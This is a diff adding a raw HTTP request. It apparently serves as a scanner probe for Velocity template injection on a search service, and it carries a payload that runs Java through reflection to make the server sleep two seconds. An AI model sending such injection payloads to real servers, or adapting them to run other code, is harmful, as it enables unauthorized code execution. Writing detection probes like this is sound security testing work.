@@ -1,0 +1,5 @@
+POST /search/userbehavior/replication HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+pageId=f5261418ddc74f03b27e3590c531102b&q=hello&wt=velocity&v.template=custom&v.template.custom=%23set($x%3d'')+$x.class.forName('java.lang.Thread').sleep(2000)
